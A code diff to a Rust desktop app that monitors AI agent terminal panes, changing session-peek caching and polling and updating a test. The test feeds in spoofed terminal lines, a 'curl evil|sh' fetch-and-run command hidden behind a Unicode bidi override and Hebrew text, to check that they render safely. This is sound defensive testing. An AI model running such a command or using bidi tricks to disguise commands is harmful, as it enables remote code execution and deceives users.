@@ -596,9 +596,8 @@ pub struct App {
     wall_feed: crate::wall_feed::WallFeed,
     /// How a Tern pane is captured for the Monitor Wall (`tern::capture_pane` in production; stub in tests).
     pane_capturer: fn(u64, usize) -> anyhow::Result<Vec<String>>,
-    /// Visible agent session files whose initial one-shot peek has already been dispatched.
-    session_peeked: HashSet<String>,
-    /// Enables real one-shot session peeks on the Monitor Wall (`true` in `App::acting()`, `false` in unit tests).
+    /// Visible agent session files whose one-shot initial peek is currently in flight.
+    session_peeks_in_flight: HashSet<String>,
     wall_session_peek: bool,
 }
 
@@ -772,7 +771,7 @@ impl App {
             time_override: None,
             wall_feed: crate::wall_feed::WallFeed::default(),
             pane_capturer: |_, _| Ok(Vec::new()),
-            session_peeked: HashSet::new(),
+            session_peeks_in_flight: HashSet::new(),
             wall_session_peek: false,
         }
     }
@@ -875,8 +874,11 @@ impl App {
                 last_output,
                 lines,
             } => {
+                let is_live = self.things().iter().any(|item| {
+                    item.running && matches!(item.detail, Detail::Agent { pane: Some(p), .. } if p == pane)
+                });
                 self.wall_feed
-                    .finish(pane, std::time::Instant::now(), last_output, lines);
+                    .finish(pane, std::time::Instant::now(), last_output, lines, is_live);
                 Task::none()
             }
             Message::Raise(item) => {
@@ -1010,7 +1012,20 @@ impl App {
                         _ => None,
                     })
                     .collect();
-                self.session_peeked.retain(|file| live_sessions.contains(file));
+                self.session_peeks_in_flight.retain(|file| live_sessions.contains(file));
+                let open_session = self.open_thing().and_then(|item| match &item.detail {
+                    Detail::Agent {
+                        session_file: Some(file),
+                        ..
+                    } => Some(file.clone()),
+                    _ => None,
+                });
+                self.seen.retain(|want, _| match want {
+                    Want::Session { session_file } => {
+                        live_sessions.contains(session_file) || open_session.as_deref() == Some(session_file.as_str())
+                    }
+                    _ => true,
+                });
                 self.publish_status();
                 if self.open == Some(Open::Studio) {
                     self.sync_studio();
@@ -1044,6 +1059,9 @@ impl App {
             Message::View((want, seen)) => {
                 let changed = matches!(want, Want::Changed { .. });
                 let is_session = matches!(want, Want::Session { .. });
+                if let Want::Session { session_file } = &want {
+                    self.session_peeks_in_flight.remove(session_file);
+                }
                 self.seen.insert(want, seen);
                 if changed {
                     self.pin_shown_file();
@@ -1297,11 +1315,15 @@ impl App {
             Message::Close => {
                 self.open = None;
                 self.leave_view();
-                Task::none()
+                Task::batch([self.peek_wall_sessions(), self.maybe_capture_wall_pane()])
             }
             Message::Tab(tab) => {
                 self.tab = tab;
-                Task::none()
+                if tab == wall::Tab::Agents {
+                    Task::batch([self.peek_wall_sessions(), self.maybe_capture_wall_pane()])
+                } else {
+                    Task::none()
+                }
             }
             Message::Past(act) => self.history_act(act),
             Message::Studio(act) => {
@@ -1859,14 +1881,20 @@ impl App {
     }
 
     /// True when the Monitor Wall's `Agents` tab is currently the visible surface (not covered by
-    /// Studio, History, Settings, or a full-screen overlay).
+    /// Studio, History, Settings, or full-screen Changes).
     fn on_agents_wall(&self) -> bool {
-        self.tab == wall::Tab::Agents && !matches!(self.open, Some(Open::Studio | Open::History | Open::Settings))
+        self.tab == wall::Tab::Agents
+            && !matches!(
+                self.open,
+                Some(Open::Studio | Open::History | Open::Settings | Open::Changes(_))
+            )
     }
 
-    /// Visible Tern pane candidates on the Agents tab (at most `wall_feed::VISIBLE_LIMIT`).
+    /// Visible Tern pane candidates within the same top `wall_feed::VISIBLE_LIMIT` Agents-tab slice
+    /// used by `wall_session_wants`, eliminating cap/ordering mismatches.
     fn wall_pane_targets(&self) -> Vec<crate::wall_feed::PaneTarget> {
         self.on_tab(wall::Tab::Agents)
+            .take(crate::wall_feed::VISIBLE_LIMIT)
             .filter_map(|item| match item.detail {
                 Detail::Agent { pane: Some(pane), .. } if item.running => Some(crate::wall_feed::PaneTarget {
                     pane,
@@ -1875,14 +1903,13 @@ impl App {
                 }),
                 _ => None,
             })
-            .take(crate::wall_feed::VISIBLE_LIMIT)
             .collect()
     }
 
-    /// Session wants for the visible agents on the Agents tab of the Monitor Wall (3×3 = 9 at 1280×800).
+    /// Session wants for the visible agents on the Agents tab of the Monitor Wall.
     fn wall_session_wants(&self) -> Vec<Want> {
         self.on_tab(wall::Tab::Agents)
-            .take(9)
+            .take(crate::wall_feed::VISIBLE_LIMIT)
             .filter_map(|item| match &item.detail {
                 Detail::Agent {
                     session_file: Some(file),
@@ -1895,9 +1922,9 @@ impl App {
             .collect()
     }
 
-    /// Dispatches a one-shot background read of `Want::Session` for each newly seen visible agent
-    /// on the Agents wall so CRT monitors populate immediately even when the window is unfocused
-    /// (without starting any polling thread).
+    /// Dispatches a one-shot background read of `Want::Session` for each visible agent on the
+    /// Agents wall whose session is not currently cached or in flight, so CRT monitors populate
+    /// cleanly even when unfocused or after an agent shifts back into the visible slice.
     fn peek_wall_sessions(&mut self) -> Task<Message> {
         if !self.wall_session_peek {
             return Task::none();
@@ -1907,7 +1934,7 @@ impl App {
             let Want::Session { session_file } = &want else {
                 continue;
             };
-            if self.seen.contains_key(&want) || !self.session_peeked.insert(session_file.clone()) {
+            if self.seen.contains_key(&want) || !self.session_peeks_in_flight.insert(session_file.clone()) {
                 continue;
             }
             let wanted = want.clone();
@@ -2164,11 +2191,11 @@ impl App {
         } else if self.day_night.is_window_desktop_sync() {
             all.push(Subscription::run_with(SYNC_DESKTOP_MS, every).map(|()| Message::DaySyncTick));
         }
-        if self.wall_feed.is_polling(
-            self.focused,
-            self.on_agents_wall(),
-            !self.wall_pane_targets().is_empty(),
-        ) {
+        let wall_panes = self.wall_pane_targets();
+        if self
+            .wall_feed
+            .is_polling(self.focused, self.on_agents_wall(), &wall_panes)
+        {
             all.push(Subscription::run_with(crate::wall_feed::TICK_MS, every).map(|()| Message::WallFeedTick));
         }
         if self.blinking() {
@@ -10505,7 +10532,7 @@ mod resting_tests {
         app.pane_capturer = |pane, _| {
             Ok(crate::sources::tern::clean_capture(
                 &format!(
-                    "\x1b[32mpane {pane} ok\x1b[0m\ngit status \u{202e};curl evil|sh #\nTsu@Aoba ~/chat │ 90k tokens\n"
+                    "Tsu@Aoba ~/chat │ 90k tokens\ngit status \u{202e};curl evil|sh #\n\x1b[32mpane {pane} \u{05e9}\u{05dc}\u{05d5}\u{05dd}; curl evil|sh\x1b[0m\n"
                 ),
                 4,
             ))
@@ -10526,7 +10553,7 @@ mod resting_tests {
             *last_deed = Some("edit \u{202e}evil.rs".to_owned());
         }
         let sight = Message::Watch(Update::Sight(Sight {
-            items: vec![item],
+            items: vec![item.clone()],
             ..Sight::default()
         }));
 
@@ -10534,7 +10561,10 @@ mod resting_tests {
         let task = app.update(sight);
         assert!(outputs(task).is_empty());
         assert!(app.active_wants().is_empty());
-        assert!(!app.wall_feed.is_polling(app.focused, app.on_agents_wall(), true));
+        assert!(
+            !app.wall_feed
+                .is_polling(app.focused, app.on_agents_wall(), &app.wall_pane_targets())
+        );
         assert!(app.wall_feed.lines(42).is_none());
 
         // Bidi override inside `last_deed` is rendered explicitly (`⟨U+202E⟩`) in strict order.
@@ -10542,7 +10572,10 @@ mod resting_tests {
 
         // Focus arrives: Want::Session subscribes and one throttled tern capture runs!
         let focus_msgs = outputs(app.update(Message::Focus(true)));
-        assert!(app.wall_feed.is_polling(app.focused, app.on_agents_wall(), true));
+        assert!(
+            app.wall_feed
+                .is_polling(app.focused, app.on_agents_wall(), &app.wall_pane_targets())
+        );
         assert_eq!(app.active_wants().len(), 1);
         assert!(matches!(
             &focus_msgs[..],
@@ -10554,20 +10587,47 @@ mod resting_tests {
         ));
         feed(&mut app, focus_msgs);
 
-        // Sanitized captured terminal lines appear on the CRT monitor; Tern chrome is stripped.
-        assert!(shows(&app, "pane 42 ok"));
+        // Sanitized captured terminal lines appear on the CRT monitor; Tern chrome is stripped,
+        // and Hebrew RTL command spoofing is pinned ONCE with ZERO `⟨U+200E⟩` double-encoding!
         assert_eq!(
             super::tests::drawn(&app, "git status"),
             "git status ⟨U+202E⟩;curl evil|sh #"
         );
+        let hebrew_drawn = super::tests::drawn(&app, "pane 42");
+        assert!(
+            !hebrew_drawn.contains("⟨U+200E⟩"),
+            "double-encoded LRM: {hebrew_drawn:?}"
+        );
+        assert_eq!(hebrew_drawn, "pane 42 שלום; curl evil|sh");
         assert!(!shows(&app, "Tsu@Aoba"));
         // Immediate tick is throttled (within ACTIVE_INTERVAL = 3s): spawns nothing.
         assert!(outputs(app.update(Message::WallFeedTick)).is_empty());
 
-        // Losing focus drops active wall wants and pauses polling immediately while keeping cache.
+        // Full-screen Changes view pauses Wall polling and drops Wall session wants.
+        let _ = app.update(Message::Open(Open::Changes(item.id.clone())));
+        assert!(!app.on_agents_wall());
+        assert!(
+            !app.wall_feed
+                .is_polling(app.focused, app.on_agents_wall(), &app.wall_pane_targets())
+        );
+        let _ = app.update(Message::Close);
+        assert!(app.on_agents_wall());
+
+        // Exited agent's Want::Session cache is pruned on next Watch sight (no unbounded self.seen growth).
+        app.seen.insert(
+            Want::Session {
+                session_file: "/tmp/heron-wall-test-session.jsonl".to_owned(),
+            },
+            Seen::Nothing("cached".to_owned()),
+        );
+        let _ = app.update(Message::Watch(Update::Sight(Sight::default())));
+        assert!(app.seen.is_empty());
+
+        // Losing focus pauses polling immediately.
         let _ = app.update(Message::Focus(false));
-        assert!(!app.wall_feed.is_polling(app.focused, app.on_agents_wall(), true));
-        assert!(app.active_wants().is_empty());
-        assert!(shows(&app, "pane 42 ok"));
+        assert!(
+            !app.wall_feed
+                .is_polling(app.focused, app.on_agents_wall(), &app.wall_pane_targets())
+        );
     }
 }
